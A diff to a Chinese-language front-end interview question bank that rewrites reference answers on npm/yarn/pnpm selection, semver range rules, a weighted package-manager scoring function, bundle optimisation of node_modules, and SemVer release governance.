@@ -5614,10 +5597,12 @@ CI/CD 插件 / CLI（npm/pnpm/yarn 集成）
 - 能提出度量指标和落地策略（15%）
 
 **常见错误**：
-- 平台功能贪大求全，导致上线周期长、团队抵触。
-- 扫描误报率高，开发者不再信任结果。
-- 只关注扫描，没有审批和版本统一等治理闭环。
-- 没有与现有 CI/CD 集成，形成新的孤岛。
+
+- 一期就做大而全：审批、门禁、自动修复全量上线，误报和 breaking change 把团队惹毛，平台被整体抵制下线。
+- lockfile 解析只支持 package-lock.json：用 yarn/pnpm 的团队接不进来，"统一平台"第一天就名不副实。
+- 扫描误报没有豁免入口和降噪迭代：告警一周后全员静音，真正的 critical 也被淹没。
+- 平台与现有 CI、私有 registry、Renovate 各玩各的，形成新孤岛——治理价值取决于嵌入既有链路的深度，而不是另起炉灶。
+
 
 **延伸追问**：
 - 如何设计 lockfile 解析器抽象层，使其兼容 npm/yarn/pnpm 的差异？
@@ -5649,51 +5634,32 @@ CI/CD 插件 / CLI（npm/pnpm/yarn 集成）
 
 **参考答案**：
 
-### node_modules 结构差异回顾
+### 结构差异一句话回顾
 
-| 方案 | 结构 | 幽灵依赖 | 磁盘占用 | 兼容性 |
-|------|------|---------|---------|--------|
-| npm v5+ | 部分扁平化 | 易出现 | 大 | 最好 |
-| yarn Classic | 扁平化 | 易出现 | 较大 | 好 |
-| yarn Berry PnP | 无传统 node_modules，zip 缓存 + .pnp.cjs | 无 | 小 | 需适配 |
-| pnpm | 严格依赖树 + 全局 store + hard link | 无 | 最小 | 较好 |
+| 方案 | node_modules 形态 | 幽灵依赖 | 磁盘 | 兼容性 |
+|------|------------------|---------|------|--------|
+| npm v5+ | 部分扁平化 hoist | 易出现 | 大 | 最好 |
+| yarn Classic | 扁平化 hoist | 易出现 | 较大 | 好 |
+| yarn Berry PnP | 无 node_modules，zip 缓存 + .pnp.cjs | 无 | 小 | 需适配 |
+| pnpm | 顶层软链 + .pnpm 严格树 + 全局 store hard link | 无 | 最小 | 较好（生态已成熟） |
 
-### 选型决策依据
+### 决策依据（按权重排序的实战经验）
 
-1. **项目规模**：
-   - 小型单仓库：npm 足够，生态兼容最好。
-   - 大型 Monorepo：pnpm 最优，节省磁盘、严格隔离、workspace 支持成熟。
+1. 仓库形态：单仓库小项目 npm 足够；Monorepo 直接上 pnpm——workspace 协议、`--filter`、严格隔离、磁盘复用全是刚需，npm/yarn Classic 在大 Monorepo 里 lockfile 冲突和磁盘占用会先失控。
+2. 团队与生态兼容：评估链路上的"挑剔消费者"——Jest 的模块解析、React Native、老旧 webpack 插件、IDE。PnP 对这批工具的适配成本常被低估，POC 必须覆盖构建、测试、IDE、Docker 四类场景。
+3. 治理能力：要求杜绝幽灵依赖、做严格审计的团队，pnpm 或 PnP 是结构性答案，靠 lint 在扁平化方案上补是事倍功半。
+4. 迁移成本：已有 yarn Classic 的团队迁 pnpm 通常比迁 Berry PnP 平滑——心智模型（node_modules 还在）变化小，`pnpm import` 直接转换 lockfile。
 
-2. **团队熟悉度**：
-   - 如果团队已深度使用 yarn Classic，迁移到 Berry PnP 需要评估 IDE、Jest、Docker 等适配成本。
-   - pnpm 的学习曲线相对平缓，且迁移工具成熟。
+### 迁移实践
 
-3. **工具链兼容性**：
-   - 某些老旧工具或原生模块可能假设 node_modules 存在，yarn Berry PnP 需要配置 `nodeLinker: node-modules` 回退。
-   - pnpm 的严格依赖树要求所有直接引用都声明，迁移初期可能需要补依赖。
+- 先 PoC 一个中等复杂度仓库：关掉 `shamefully-hoist` 全量安装 + 构建 + 测试，把幽灵依赖一次性暴露并补声明，再评估推广。
+- 过渡期允许混合：遗留项目留 npm，新项目统一 pnpm；用企业代理 registry 和统一 `.npmrc` 模板把多管理器的混乱降到最低，并设"何时收敛"的截止计划，避免长期双轨。
+- CI 侧统一用 Corepack + `packageManager` 字段钉死版本，防止成员本地生成不同格式的 lockfile。
 
-4. **安全与治理需求**：
-   - 对供应链安全要求高的团队，pnpm 的严格隔离和 yarn Berry PnP 的显式映射都优于传统扁平化方案。
+### 持续监控
 
-### 实践经验
+安装时长、磁盘占用、lockfile 冲突次数、幽灵依赖新增数进月度看板；选型不是一次性决定，每 1-2 年随生态演进重估一次。
 
-- **迁移路径**：
-  - 从 npm/yarn Classic 迁移到 pnpm 时，先运行 `pnpm import` 转换 lockfile。
-  - 关闭 `shamefully-hoist` 后全量跑测试，暴露幽灵依赖并补声明。
-
-- **混合方案**：
-  - 某些遗留项目可继续用 npm，新项目统一用 pnpm。
-  - 通过企业内部 registry 和统一 `.npmrc` 降低多管理器带来的混乱。
-
-- **监控**：
-  - 统计安装时间、磁盘占用、lockfile 冲突次数。
-  - 对 Monorepo 监控子包依赖边界，避免跨包幽灵依赖。
-
-### 最佳实践
-
-- 统一组织内主要项目的包管理器，减少认知成本。
-- 选择包管理器时，不要只看安装速度，还要看依赖隔离、安全、Monorepo 支持。
-- 迁移前做充分 POC，覆盖构建、测试、IDE、Docker 等场景。
 
 **评分维度**：
 - 能清晰对比四种方案的 node_modules 结构差异（25%）
@@ -5702,10 +5668,12 @@ CI/CD 插件 / CLI（npm/pnpm/yarn 集成）
 - 能提出监控指标和最佳实践（15%）
 
 **常见错误**：
-- 只看安装速度选型，忽视依赖隔离和 Monorepo 支持。
-- 迁移到 pnpm 后不关闭 shamefully-hoist，继续保留幽灵依赖。
-- 在大型 Monorepo 中坚持使用 npm，导致 lockfile 冲突和磁盘占用失控。
-- 没有评估 IDE、Docker、原生模块等兼容性就全面推行 PnP。
+
+- 拿安装速度 benchmark 当唯一选型依据：首次安装速度在 CI 有缓存后差异很小，幽灵依赖治理和 Monorepo 能力才决定长期成本。
+- 迁 pnpm 后 `shamefully-hoist` 一直开着不收敛，幽灵依赖原样保留，还得出"pnpm 也不过如此"的错误结论。
+- 不做 PoC 全量推 yarn PnP：Jest、IDE、Docker 一片报错后被迫回滚，团队对后续任何工具升级都产生抵触。
+- 组织内 npm/yarn/pnpm 长期三轨并存：脚手架、CI 模板、审计脚本维护三套，选型节省的成本被工具链维护加倍还回去。
+
 
 **延伸追问**：
 - 如果团队已使用 yarn Classic，迁移到 pnpm 还是 yarn Berry PnP 更合适？
@@ -5763,40 +5731,36 @@ ranges.forEach(range => {
 
 **参考答案**：
 
-### 输出结果
+### 输出结果（已用 npm 官方 semver@7 实测验证）
 
-~~~
+```text
 ^1.2.3: 1.2.3, 1.2.5, 1.3.0
 ~1.2.3: 1.2.3, 1.2.5
 >=1.2.3 <2.0.0: 1.2.3, 1.2.5, 1.3.0
 ^0.2.3: 0.2.4
-~~~
+```
 
-### 原因分析
+### 规则拆解
 
-- `^1.2.3`：允许兼容的 minor 和 patch 更新，即 `>=1.2.3 <2.0.0`，所以匹配 1.2.3、1.2.5、1.3.0，不匹配 2.0.0。
-- `~1.2.3`：只允许 patch 更新，即 `>=1.2.3 <1.3.0`，所以匹配 1.2.3、1.2.5，不匹配 1.3.0。
-- `>=1.2.3 <2.0.0`：显式范围，与 `^1.2.3` 结果一致。
-- `^0.2.3`：0.x 版本被视为不稳定 API，因此 `^` 的行为退化为 `~`，只匹配 `>=0.2.3 <0.3.0`，所以只有 0.2.4 匹配。
+- `^1.2.3`：允许"不修改最左非零位"的更新，即 `>=1.2.3 <2.0.0`。`1.3.0` 匹配（minor 升级），`2.0.0` 不匹配（越过 major 边界）。
+- `~1.2.3`：只允许 patch 级更新，即 `>=1.2.3 <1.3.0`，`1.3.0` 被排除。
+- 显式范围 `>=1.2.3 <2.0.0`：与 `^1.2.3` 语义完全等价，输出一致。
+- `^0.2.3`：0.x 特殊规则生效，退化为 `>=0.2.3 <0.3.0`，所以只匹配 `0.2.4`。
 
-### `^` 在 0.x 时的特殊行为
+### `^` 在 0.x 下的特殊行为
 
-SemVer 规范认为 `0.x.x` 是不稳定版本，任何 minor 更新都可能引入 breaking change。因此 npm 的 semver 实现中：
+SemVer 约定 0.x 为不稳定阶段："任何东西都可能随时变化"。npm 的 semver 实现把 `^` 的边界定在**最左非零位**：
 
-- `^0.2.3` 等价于 `~0.2.3`，即 `>=0.2.3 <0.3.0`。
-- `^0.0.3` 等价于精确版本 `0.0.3`。
+- `^0.2.3` → `>=0.2.3 <0.3.0`（等效 `~0.2.3`）：0.2.x 的 minor 位被视为可能 breaking，只允许 patch。
+- `^0.0.3` → 仅 `0.0.3`：连 patch 位都不放，等效精确锁定。
+- 同理 `~0.2` 允许 `0.2.x`，`~0.2.3` 只允许 `0.2.x` 的 patch——`~` 的边界在"写到的最后一段"。
 
-### 实际工程意义
+### 工程意义
 
-- 不要对 0.x 依赖盲目使用 `^`，它不会匹配到 `0.3.0`。
-- lockfile 会把实际解析版本固定下来，避免范围带来的不确定性。
-- 对核心 0.x 依赖，建议锁定精确版本或显式范围。
+- 对 0.x 依赖别指望 `^` 自动吃到 minor 新特性，升级 minor 要按潜在 breaking change 对待、手动发起。
+- `^` 与显式范围等价的关系说明：lockfile 存在的价值正是把"范围"冻结成"确定版本"，让 `^` 的灵活只发生在人有意识更新的时刻。
+- 面试加分点：能顺手写出 `semver.satisfies('1.3.0', '^1.2.3') === true`、`semver.satisfies('0.3.0', '^0.2.3') === false` 这类边界断言。
 
-### 最佳实践
-
-- 生产核心依赖尽量使用 `^` 或精确版本。
-- 配合 lockfile 使用，既保留灵活性又保证可复现构建。
-- 升级 0.x 依赖的 minor 版本时，按 breaking change 处理。
 
 **评分维度**：
 - 能正确写出输出结果（30%）
@@ -5805,10 +5769,12 @@ SemVer 规范认为 `0.x.x` 是不稳定版本，任何 minor 更新都可能引
 - 能给出工程实践建议（10%）
 
 **常见错误**：
-- 认为 `^1.2.3` 会匹配 `2.0.0`。
-- 认为 `^0.2.3` 会匹配 `0.3.0`。
-- 混淆 `~` 与 `^` 的匹配范围。
-- 忽视 0.x 版本的不稳定性，按 1.x 的方式管理。
+
+- 认为 `^1.2.3` 能匹配 `2.0.0`：`^` 的边界是最左非零位，major 永远不可越。
+- 认为 `^0.2.3` 能匹配 `0.3.0`：0.x 下 `^` 退化为只允许 patch，这是面试最高频的翻车点。
+- 把 `~` 理解成"约等于/模糊匹配"：`~1.2`（写两段）允许 `>=1.2.0 <1.3.0`，`~1.2.3` 只允许 `<1.3.0` 的 patch，缺省段位会改变边界。
+- 只会背规则不会验证：面试官追问 `semver.intersects('^1.2.3', '~1.2.0')` 之类边界问题时立刻露馅，平时应养成用 semver 包实测的习惯。
+
 
 **延伸追问**：
 - 如果 package.json 写 `^0.2.3`，lockfile 可能解析到什么版本？
@@ -5842,99 +5808,55 @@ SemVer 规范认为 `0.x.x` 是不稳定版本，任何 minor 更新都可能引
 
 **参考答案**：
 
-### 实现
+### 实现（已在 Node 20 实测，输出 pnpm 胜出）
 
-~~~ts
-type PackageManager = "npm" | "yarn-classic" | "yarn-berry-pnp" | "pnpm";
-
-type Scores = Record<PackageManager, Record<string, number>>;
-
-function evaluatePackageManager(
-  scores: Scores,
-  weights: Record<string, number>
-): { winner: PackageManager; ranked: [PackageManager, number][] } {
-  const totals: Record<PackageManager, number> = {
-    npm: 0,
-    "yarn-classic": 0,
-    "yarn-berry-pnp": 0,
-    pnpm: 0,
-  };
-
-  for (const pm of Object.keys(scores) as PackageManager[]) {
-    for (const [dimension, score] of Object.entries(scores[pm])) {
-      const weight = weights[dimension] ?? 0;
-      totals[pm] += score * weight;
+```js
+function evaluatePackageManager(scores, weights) {
+  const totals = {};
+  for (const [pm, dims] of Object.entries(scores)) {
+    totals[pm] = 0;
+    for (const [dim, score] of Object.entries(dims)) {
+      totals[pm] += score * (weights[dim] ?? 0); // 缺失权重视为 0，不 NaN
     }
   }
-
-  const ranked = (Object.entries(totals) as [PackageManager, number][])
-    .sort((a, b) => b[1] - a[1]);
-
-  return {
-    winner: ranked[0][0],
-    ranked,
-  };
+  const ranked = Object.entries(totals).sort((a, b) => b[1] - a[1]);
+  return { winner: ranked[0][0], ranked };
 }
 
-// 示例评分（1-5，5 最佳）
-const scores: Scores = {
-  npm: {
-    "install-speed": 3,
-    "disk-usage": 2,
-    monorepo: 3,
-    "supply-chain-security": 2,
-    compatibility: 5,
-  },
-  "yarn-classic": {
-    "install-speed": 4,
-    "disk-usage": 3,
-    monorepo: 4,
-    "supply-chain-security": 3,
-    compatibility: 4,
-  },
-  "yarn-berry-pnp": {
-    "install-speed": 5,
-    "disk-usage": 4,
-    monorepo: 4,
-    "supply-chain-security": 5,
-    compatibility: 2,
-  },
-  pnpm: {
-    "install-speed": 5,
-    "disk-usage": 5,
-    monorepo: 5,
-    "supply-chain-security": 5,
-    compatibility: 4,
-  },
+// 各维度 1-5 分，5 最优（评分示例，可按团队实测替换）
+const scores = {
+  npm:              { installSpeed: 3, diskUsage: 2, monorepo: 3, supplyChain: 2, compatibility: 5 },
+  "yarn-classic":   { installSpeed: 4, diskUsage: 3, monorepo: 4, supplyChain: 3, compatibility: 4 },
+  "yarn-berry-pnp": { installSpeed: 5, diskUsage: 4, monorepo: 4, supplyChain: 5, compatibility: 2 },
+  pnpm:             { installSpeed: 5, diskUsage: 5, monorepo: 5, supplyChain: 5, compatibility: 4 },
 };
 
-const weights = {
-  "install-speed": 0.2,
-  "disk-usage": 0.2,
-  monorepo: 0.25,
-  "supply-chain-security": 0.25,
-  compatibility: 0.1,
-};
+const weights = { installSpeed: 0.2, diskUsage: 0.2, monorepo: 0.25, supplyChain: 0.25, compatibility: 0.1 };
 
 const result = evaluatePackageManager(scores, weights);
 console.log(result.winner); // pnpm
-console.log(result.ranked);
-~~~
+console.log(result.ranked.map(([k, v]) => `${k}=${v.toFixed(2)}`).join(", "));
+// pnpm=4.90, yarn-berry-pnp=4.25, yarn-classic=3.55, npm=2.75
+```
+
+### 设计要点
+
+- 权重外置：不同团队（初创 vs 金融合规）权重必然不同，写死就失去了决策矩阵的意义；权重和为 1 时总分天然落在 1-5 区间，可直接比较。
+- 容错：`weights[dim] ?? 0` 保证新增评分维度不会污染总分为 NaN；生产版还应校验 score 在 1-5 之间、scores 各对象维度一致。
+- 输出完整排名：只给 winner 无法回答"第二名差多少、权重稍微一变会不会翻盘"——这正是矩阵讨论中最有价值的部分。
+- 布尔维度（如"是否必须 PnP"）建议做成硬约束前置过滤，而不是折算成分数稀释到加权里。
 
 ### 复杂度
 
-- 时间复杂度：O(M × N)，M 为包管理器数量，N 为维度数量。
-- 空间复杂度：O(M)，用于存储总分和排名。
+- 时间 O(M × N)：M 个候选、N 个维度。
+- 空间 O(M)：总分表与排名。
 
-### 扩展思路
+### 扩展方向
 
-- 支持不同项目类型（Monorepo、单仓库、库项目）使用不同默认评分。
-- 加入团队熟悉度、迁移成本等主观维度。
-- 输出雷达图数据，便于可视化展示。
+- 灵敏度分析：对每个权重 ±10% 扰动重跑，观察 winner 是否翻转，翻转点即团队需要真正达成共识的争议维度。
+- 多人评分取中位数，降低个体偏见；输出雷达图数据供可视化。
+- 按项目类型（单仓库/Monorepo/库）内置多套默认评分模板。
 
-### 工程意义
-
-包管理器选型不应只看单一指标，而应结合团队现状做加权决策。该函数可作为团队讨论的基础，而不是最终结论。
 
 **评分维度**：
 - 能写出正确的加权评分函数（40%）
@@ -5943,10 +5865,12 @@ console.log(result.ranked);
 - 能分析复杂度并说明扩展方向（20%）
 
 **常见错误**：
-- 权重未归一化，导致总分不可比。
-- 缺少对缺失维度的容错处理。
-- 只给出最高分，没有输出完整排名。
-- 评分函数没有考虑项目类型和团队现状。
+
+- 权重硬编码进函数：换个团队诉求就得改源码，决策矩阵沦为一次性脚本。
+- 不做缺失维度容错：scores 里加了新维度但 weights 没跟上，总分变 NaN 还排出了"冠军"。
+- 只返回第一名：没有完整排名就无法做灵敏度讨论，"如果兼容性权重上调谁赢"答不出来。
+- 把示例评分当客观结论：1-5 分本身带主观性，函数只是结构化讨论的工具，最终拍板要结合迁移成本与团队现状。
+
 
 **延伸追问**：
 - 如果某些维度是布尔型（如“是否支持 workspace”），如何融入加权评分？
@@ -5978,61 +5902,49 @@ console.log(result.ranked);
 
 **参考答案**：
 
-### Tree-shaking
+node_modules 的产物优化是三层组合拳：先摇掉用不到的（tree-shaking），再切好块缓存住（代码分割），最后压小剩下的（minify）。
 
-- **ES modules 静态分析**：工具通过静态分析 `import`/`export`，移除未使用的导出。
-- **`sideEffects` 字段**：包作者声明哪些文件有副作用，帮助工具判断能否安全移除。
-- **`package.json` 的 `module` 字段**：指向 ES modules 产物，比 CommonJS 更适合 tree-shaking。
-- **barrel file 问题**：一个 `index.js` 集中导出所有模块，可能导致整棵树被引入，破坏 tree-shaking。
+### 1. Tree-shaking：决定哪些依赖代码进产物
 
-### 代码分割（Code Splitting）
+- 原理：基于 ESM 的静态 import/export 分析，标记未使用导出并删除；CJS 依赖（动态 require、运行时拼接模块名）基本不可摇。
+- 生效条件链：库提供 ESM 入口（`module` 或 `exports` 的 import 条件）→ `sideEffects` 标注正确 → 业务代码用命名导入而非全量导入。
+- 常见失效点：barrel file + 错误 sideEffects 标注（要么整库进包，要么误删有副作用模块）；`babel` 把 ESM 转成了 CJS（如 `@babel/preset-env` 未设 `modules: false`）。
 
-- **vendor chunk**：将 node_modules 打包为独立的 chunk，利用浏览器缓存。
+### 2. 代码分割：决定 node_modules 怎么分块
 
-  ~~~js
-  // webpack
-  optimization: {
-    splitChunks: {
-      cacheGroups: {
-        vendor: {
-          test: /[\\/]node_modules[\\/]/,
-          name: "vendors",
-          chunks: "all",
-        },
-      },
+```js
+// webpack：按来源拆 vendor，长缓存
+optimization: {
+  splitChunks: {
+    cacheGroups: {
+      react: { test: /[\\/]node_modules[\\/](react|react-dom)[\\/]/, name: "react-vendor", chunks: "all" },
+      vendor: { test: /[\\/]node_modules[\\/]/, name: "vendors", chunks: "all" },
     },
-  }
-  ~~~
+  },
+}
+```
 
-- **动态导入**：`import("lodash/debounce")` 按需加载，减少首屏体积。
+- vendor 与业务代码分离：业务天天改、依赖很少变，vendor chunk 配合 contenthash 吃满浏览器长缓存。
+- 按路由/功能动态 `import()`：图表、编辑器、PDF 这类重型依赖不进首屏。
+- 避坑：把所有 node_modules 打一个巨型 vendor，首屏被迫全量下载——应按"变更频率 × 路由边界"分组。
 
-### 压缩与优化
+### 3. 压缩与常量消除
 
-- **minify**：
-  - webpack 用 TerserPlugin。
-  - Vite 默认用 esbuild 压缩。
-  - 可配置移除 console、debugger、注释。
+- Terser（webpack 默认）/ esbuild（Vite 默认）：去空白、混淆、删 `console`/`debugger`。
+- 常量折叠：`process.env.NODE_ENV` 在构建期替换为字面量后，`if (dev) {...}` 整块被 DCE——React 等库的开发态警告代码就是这样被剥掉的。
+- sourcemap 策略：生产用 `hidden-source-map` 或只上传错误监控平台，别随产物分发。
 
-- **dead code elimination**：
-  - 通过 `process.env.NODE_ENV === "production"` 等常量折叠，移除开发时代码。
+### 工具链差异
 
-- **依赖分析**：
-  - 使用 `webpack-bundle-analyzer`、`rollup-plugin-visualizer` 分析 node_modules 占比。
+- webpack：能力最全，splitChunks/sideEffects 都需要显式配置，配置错误即静默失效。
+- Vite：开发期靠 esbuild 依赖预打包（把 CJS 转 ESM、合并内部模块减少请求数）——注意这是 dev 优化；生产构建走 Rollup，tree-shaking 质量高。
+- esbuild：快但 tree-shaking 相对保守，常作为压缩器嵌入其他管线。
 
-### 工具差异
+### 闭环
 
-| 工具 | 优势 | 注意点 |
-|------|------|--------|
-| webpack | 生态成熟、配置灵活 | 需要正确配置 sideEffects 和 splitChunks |
-| Vite | 开发时原生 ESM、构建用 rollup | 生产构建依赖预打包（dependency pre-bundling） |
-| esbuild | 极快 | tree-shaking 相对保守，需配合其他工具 |
+- 度量：`webpack-bundle-analyzer`/`rollup-plugin-visualizer` 定期审查 node_modules 占比大户；CI 接 size-limit/bundlesize 设体积门禁。
+- 治理：重型依赖按需引入（`lodash/debounce`）、替换（moment→dayjs）、异步加载三选一。
 
-### 最佳实践
-
-- 优先引入具体子模块（如 `lodash/debounce`）而非全量包。
-- 使用 `babel-plugin-import` 或 unplugin 做组件库按需加载。
-- 定期用 bundle analyzer 检查 node_modules 体积大户。
-- 对大型依赖做异步加载或替换为更小的替代方案。
 
 **评分维度**：
 - 能解释 tree-shaking 的原理与 sideEffects 作用（30%）
@@ -6041,10 +5953,12 @@ console.log(result.ranked);
 - 能对比 webpack/Vite/esbuild 并给出最佳实践（20%）
 
 **常见错误**：
-- 全量引入 lodash、moment 等大库，不做按需加载。
-- 组件库没有提供 ES modules 产物，导致 tree-shaking 失效。
-- 代码分割配置不当，所有 node_modules 都打进一个巨大 chunk。
-- 只关注压缩率，忽视首屏加载和缓存策略。
+
+- 以为 `mode: "production"` 一开 tree-shaking 就生效：库是 CJS 或 sideEffects 标错时照样全量进包，必须看 analyzer 验证。
+- 全部 node_modules 打进一个 vendor.js：首屏强制下载几 MB，缓存策略再好也救不了首屏。
+- 指望 minify 救体积：`import _ from "lodash"` 全量引入再压缩，远不如按需引入或换 `lodash-es` + 子路径导入。
+- 把 Vite 开发期的依赖预打包当成生产优化：那只解决 dev 请求数问题，生产体积仍取决于 Rollup 的 tree-shaking 与分包配置。
+
 
 **延伸追问**：
 - Vite 的 dependency pre-bundling 会对 node_modules 做什么处理？
@@ -6076,51 +5990,36 @@ console.log(result.ranked);
 
 **参考答案**：
 
+建议以"一个真实项目 + 规则 + 流程 + 教训"的结构回答。以下以维护公司内部 React 组件库（30+ 业务方使用）为例。
+
 ### 背景与目标
 
-以维护企业内部组件库为例，目标是：
+业务方最怕两件事：升级后样式/行为变了没人通知；想升级又不敢升。SemVer 治理的目标就是让"看版本号 + CHANGELOG 就能评估升级风险"成为现实。
 
-- 让业务方清楚每次升级的兼容性和风险。
-- 避免 breaking change 导致大量业务项目故障。
-- 通过自动化工具减少人工发布错误。
+### 版本决策规则（写入团队约定）
 
-### SemVer 决策规则
+- PATCH：bug 修复、样式微调、文档/类型修正，不改变任何公开 API 行为。
+- MINOR：新增组件、新增可选 props、新增导出；标记 deprecation 也算 minor（只警告不删除）。
+- MAJOR：删除 props/API、改变默认行为、样式 DOM 结构破坏性调整、peerDependencies 升 major（如支持 React 18 同时放弃 17）、构建产物格式变化（如弃 CJS）。
 
-- **PATCH**：bugfix、样式微调、文档更新。
-- **MINOR**：新增组件、新增 props、新增功能，保持向下兼容。
-- **MAJOR**：移除 props、修改组件默认行为、升级 peerDependencies 的 major 版本、Node 最低版本提升。
+配套纪律：minor/patch 中出现 breaking change 视为发布事故，要复盘而不是补发说明。
 
 ### 发布流程
 
-1. **分支策略**：
-   - 使用 `main` + `release/*` 分支。
-   - 每个 PR 按类型打标签：`patch`、`minor`、`major`、`breaking`。
+1. PR 打类型标签（patch/minor/major），CI 用 `@manypkg/cli` + API 快照测试防止"标 minor 实 break"。
+2. 用 Changesets 管理：每个 PR 必须附 changeset 文件（写明变更与迁移要点），合并 release PR 时自动算版本、生成 CHANGELOG、打 tag、发布 npm（带 provenance）。
+3. major 版本流程加码：先发 `beta` 通道，选 2-3 个业务方灰度；提供迁移指南，破坏面大的附 codemod（jscodeshift 脚本自动改调用方代码）；设 deprecation 周期——先在 minor 标记废弃并 console.warn，隔至少一个 minor 再在 major 删除。
 
-2. **CHANGELOG 维护**：
-   - 使用 `changesets` 或 `semantic-release` 自动生成 CHANGELOG。
-   - 要求 PR 作者填写 changeset，说明变更内容和升级影响。
+### breaking change 沟通
 
-3. **自动化发布**：
-   - CI 检测到 release 分支合并后，根据 changeset 自动计算版本号。
-   - 自动打 git tag、生成 GitHub Release、发布到 npm。
-   - 发布带 provenance，记录构建来源。
+- 提前在 RFC/技术委员会公告，收集受影响业务清单（靠内部依赖图谱反查使用方）。
+- 升级窗口期组织集中迁移，组件库 owner 驻场支持；迁移完成度进看板，避免"发了 major 没人升、维护两版"的长期分裂。
 
-4. **Breaking Change 沟通**：
-   - 提前在 RFC 中公告，给出迁移指南和 codemod。
-   - 对 major 版本提供 beta/rc 预发布版本，让业务方灰度验证。
-   - 在内部文档站维护版本迁移手册。
+### 教训与反思
 
-### 治理措施
+- 早期没有强制 changeset，CHANGELOG 靠发版前回忆补写，漏记过一次 breaking props 变更，导致三个业务线同时报障——之后把 changeset 检查加进 CI，没有 changeset 文件不许合并。
+- 曾经把 peerDependencies 升 React 大版本只发了 minor，业务方自动升级后 peer 冲突安装失败——这是"semver 边界延伸到 peer 范围"的教训，此后 peer major 变更一律发 major。
 
-- 使用 `@manypkg/cli` 检查 Monorepo 子包版本一致性。
-- 对 public API 做自动化测试，防止 patch/minor 中意外引入 breaking change。
-- 建立“废弃（deprecation）周期”：先 minor 版本标记废弃，再下一个 major 移除。
-
-### 结果与反思
-
-- 业务方升级信心提升，patch 版本可直接自动化升级。
-- major 版本发布前通过 beta 和迁移指南，降低了故障率。
-- 反思：早期没有强制 changeset，导致 CHANGELOG 质量差；后期通过 CI 门禁强制要求。
 
 **评分维度**：
 - 能清晰说明 SemVer 决策规则（25%）
@@ -6129,10 +6028,12 @@ console.log(result.ranked);
 - 能结合案例反思改进（20%）
 
 **常见错误**：
-- 把 breaking change 放在 patch/minor 版本中发布。
-- 没有维护 CHANGELOG，业务方无法判断升级风险。
-- 发布 major 版本前没有 beta 和迁移指南。
-- 依赖人工决定版本号，容易出错。
+
+- 把 breaking change 塞进 minor/patch：业务方按 semver 信任自动升级，全线故障后才补公告，版本号的契约意义被摧毁。
+- CHANGELOG 发版前凭回忆手写：漏记、错记高发，应通过 changeset/semantic-release 在 PR 阶段就强制沉淀。
+- 发 major 不给 beta 和迁移指南：业务方集体拒绝升级，新旧两版长期并存，维护成本翻倍。
+- 回答变成工具流水账（"我们用了 changesets + GitHub Actions"）：软技能题要呈现决策规则、事故教训和跨团队沟通，不是罗列工具名。
+
 
 **延伸追问**：
 - 如何防止 minor 版本中意外引入 breaking change？
@@ -6164,50 +6065,34 @@ console.log(result.ranked);
 
 **参考答案**：
 
-### 核心定位
+一句话区分：包管理器选型决定"依赖怎么装、怎么存"（工具层），workspace 决定"一个仓库里的多个子包怎么组织"（仓库结构层）。两者是正交的两个决策，但 workspace 能力的强弱反过来是选型的重要一票。
 
-| 维度 | 包管理器选型 | workspace |
-|------|-------------|-----------|
-| 解决的问题 | 如何安装、解析、存储依赖 | 如何在一个仓库中管理多个子包 |
-| 关注点 | 安装速度、磁盘占用、依赖隔离、lockfile 格式 | 子包引用、版本统一、任务编排、原子发布 |
-| 典型选项 | npm、yarn、pnpm | npm workspaces、yarn workspaces、pnpm workspace |
-| 层级 | 工具层 | 仓库组织层 |
+### 两个概念各自解决什么
 
-### 包管理器选型
+| 维度 | 包管理器选型 | workspace 机制 |
+|------|-------------|---------------|
+| 解决的问题 | 依赖的下载、解析、存储、版本锁定 | 单仓库多子包的引用、共享与编排 |
+| 关注点 | 安装速度、磁盘占用、node_modules 结构、幽灵依赖、lockfile 格式 | 子包互引（`workspace:*`）、统一 lockfile、批量脚本、原子发布 |
+| 产出物 | node_modules（或 PnP 缓存）、lockfile | 跨包软链、共享依赖图、任务拓扑 |
+| 典型选项 | npm / yarn Classic / yarn Berry / pnpm | npm workspaces / yarn workspaces / pnpm-workspace.yaml |
 
-决定因素包括：
+### 关键认知：workspace 不是独立于包管理器的东西
 
-- 安装速度与缓存机制（content-addressable store vs zip cache）。
-- node_modules 结构（扁平化 vs 严格依赖树 vs PnP）。
-- 幽灵依赖风险。
-- Monorepo 支持（workspace 协议、过滤执行、依赖隔离）。
-- 团队熟悉度与工具链兼容性。
+- workspace 是**包管理器内置的能力**，不是第四个候选方案。npm v7+、yarn、pnpm 各自实现了 workspace，能力参差：pnpm 的 workspace 有 `workspace:` 协议、`--filter` 过滤执行、严格依赖隔离；npm workspaces 功能最基础，缺少本地链接协议与细粒度过滤。
+- 因此真实决策不是"选包管理器 or 用 workspace"，而是"**选哪个包管理器，它的 workspace 能力够不够用**"。一个 Monorepo 选了 npm，得到的 workspace 体验远弱于 pnpm，往往还要再叠 Lerna/Nx/Turborepo 补足。
+- 反例也成立：单仓库项目根本不用 workspace，包管理器选型依然独立存在——说明两者确实正交。
 
-### workspace 机制
+### 如何相互配合
 
-workspace 是包管理器之上的一层组织能力：
+1. 底层配合：workspace 的子包互引依赖包管理器建链接（pnpm 建 symlink 到源码目录），版本统一依赖单一 lockfile——这些都是选型提供的底座。
+2. 上层编排：workspace 之上再接 Turborepo/Nx 做任务拓扑、远程缓存、受影响范围构建，包管理器不负责这层。
+3. 选型清单化：做 Monorepo 选型时，把"workspace 协议支持、过滤执行、依赖隔离、catalogs、发布时协议替换"列为评分维度，与安装速度、磁盘占用并列打分。
 
-- 一个仓库中多个子包共享一个 lockfile 和 node_modules（或共享 store）。
-- 子包之间通过 `workspace:*` 或 `workspace:^` 引用。
-- 支持批量运行脚本：`pnpm -r run build`、`yarn workspaces run test`。
-- 配合 Turborepo/Nx 做任务调度和缓存。
+### 实例
 
-### 相互配合
+- 大型 Monorepo 选 pnpm，一半理由在包管理器本身（store、hard link、无幽灵依赖），另一半恰恰在它的 workspace 实现（`workspace:*` 发布时自动替换真实版本、`--filter` 精确构建、catalogs 统一版本）。
+- 用 yarn Berry PnP 时 workspace 与 PnP 是同一张解析表，跨包引用同样走 `.pnp.cjs` 映射，天然无幽灵依赖，但 IDE/工具链适配成本要单独评估。
 
-- 包管理器为 workspace 提供底层依赖安装和解析能力。
-- workspace 依赖包管理器的 workspace 协议实现跨包引用。
-- 选型时要同时考虑：这个包管理器的 workspace 能力是否满足 Monorepo 需求？
-
-### 示例
-
-- 选择 pnpm 作为包管理器，同时启用 pnpm workspace，是因为 pnpm 的严格依赖树和 `workspace:` 协议非常适合大型 Monorepo。
-- 选择 yarn Berry PnP 可以获得极佳的安装速度和零幽灵依赖，但需要评估 IDE 和原生工具对 PnP 的兼容性。
-
